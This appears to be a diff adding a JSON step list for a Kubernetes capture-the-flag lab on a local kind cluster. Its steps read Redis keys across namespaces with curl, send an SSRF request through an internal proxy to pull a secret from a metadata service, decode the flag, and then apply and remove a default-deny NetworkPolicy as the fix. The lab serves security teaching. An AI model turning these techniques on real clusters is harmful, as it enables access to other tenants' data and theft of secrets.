@@ -1,0 +1,36 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Confirm the app namespaces have no NetworkPolicy",
+    "cmd": "kubectl get networkpolicy -n default\nkubectl get networkpolicy -n big-monolith\nkubectl get networkpolicy -n secure-middleware",
+    "explain": "`No resources found` three times. If secure-middleware shows `default-deny-ingress`, you left the fix from an earlier run: delete it (lab step 6) or the Redis test will fail."
+  },
+  {
+    "title": "Reach Redis across namespaces",
+    "cmd": "kubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c '(printf \"KEYS *\\r\\n\"; sleep 2) | curl -s -m4 telnet://cache-store-service.secure-middleware:6379'",
+    "explain": "`SECRETSTUFF` in the output is the evidence. Use the full name `<service>.<namespace>`: a bare `cache-store-service` only resolves inside secure-middleware."
+  },
+  {
+    "title": "Open the internal proxy (terminal 1)",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/internal-proxy-api-service 1232:3000",
+    "explain": "Leave it running and open http://127.0.0.1:1232 in your browser. The service is in `default`, so no `-n`."
+  },
+  {
+    "title": "Send the SSRF request from the web form",
+    "explain": "Endpoint: `http://metadata-db/latest/secrets/kubernetes-goat`, method `GET`, then submit. Copy the base64 string after `\"data\"` in the response (without the quotes). An error page usually means a typo in the endpoint: there is no `.svc` and no port."
+  },
+  {
+    "title": "Decode the value",
+    "cmd": "echo '<paste the data value>' | base64 -d; echo",
+    "explain": "The decoded `k8s-goat-...` line is the flag: submit it. `invalid input` from base64 means you copied the quotes or part of the JSON along with the value."
+  },
+  {
+    "title": "Fix, retest, undo",
+    "cmd": "kubectl apply -f - <<'EOF'\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: {name: default-deny-ingress, namespace: secure-middleware}\nspec: {podSelector: {}, policyTypes: [Ingress]}\nEOF\nkubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c '(printf \"KEYS *\\r\\n\"; sleep 2) | curl -s -m4 telnet://cache-store-service.secure-middleware:6379'\nkubectl -n secure-middleware delete networkpolicy default-deny-ingress",
+    "explain": "With the policy in place, no `SECRETSTUFF` comes back (judge by the data: curl exits 28 either way). The last line restores the vulnerable lab."
+  }
+]
